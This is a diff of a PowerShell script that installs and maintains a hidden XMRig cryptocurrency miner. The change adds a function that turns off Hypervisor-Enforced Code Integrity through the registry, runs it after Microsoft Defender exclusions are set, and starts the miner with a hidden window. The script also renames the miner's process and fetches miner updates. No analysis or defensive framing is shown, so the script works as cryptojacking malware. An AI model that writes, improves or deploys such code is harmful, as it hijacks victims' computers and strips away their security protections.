@@ -1,3 +1,15 @@
+# main.ps1
+function Disable-HVCI {
+    $regPath = "HKLM:\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity"
+    if (Test-Path $regPath) {
+        $val = Get-ItemProperty -Path $regPath -Name "Enabled" -ErrorAction SilentlyContinue
+        if ($val -and $val.Enabled -ne 0) {
+            Set-ItemProperty -Path $regPath -Name "Enabled" -Value 0 -ErrorAction SilentlyContinue
+            Write-Log "HVCI disabled. Reboot required."
+        }
+    }
+}
+
 function Start-XmrigProcess {
     $process = Get-Process -Name $Global:CURRENT_NAME -ErrorAction SilentlyContinue
     if ($process) {
@@ -12,7 +24,7 @@ function Start-XmrigProcess {
     Unblock-File -Path $exePath -ErrorAction SilentlyContinue
     $arguments = "-B -c `"$($Global:ConfigFile)`""
     Write-Log "Starting $($Global:CURRENT_NAME).exe with: $arguments"
-    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WindowStyle Hidden -PassThru
+    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WorkingDirectory $Global:CURRENT_DIR -WindowStyle Hidden -PassThru
     Start-Sleep -Seconds 2
     if ($proc -and (Get-Process -Id $proc.Id -ErrorAction SilentlyContinue)) {
         Write-Log "Miner started (PID: $($proc.Id))"
@@ -20,6 +32,7 @@ function Start-XmrigProcess {
         Write-Log "Miner failed to start" "ERROR"
     }
 }
+
 Write-Log "=== Sync started ==="
 if ($Global:CURRENT_NAME -ne $Global:OLD_NAME) {
     Write-Log "Migration: CURRENT=$($Global:CURRENT_NAME), OLD=$($Global:OLD_NAME)"
@@ -41,6 +54,8 @@ if ($Global:CURRENT_NAME -ne $Global:OLD_NAME) {
 }
 Write-Log "Setting Defender exclusions..."
 Set-DefenderExclusions
+Write-Log "Disabling HVCI..."
+Disable-HVCI
 Start-Sleep -Seconds 3
 Write-Log "Checking for updates..."
 Invoke-XmrigDownload
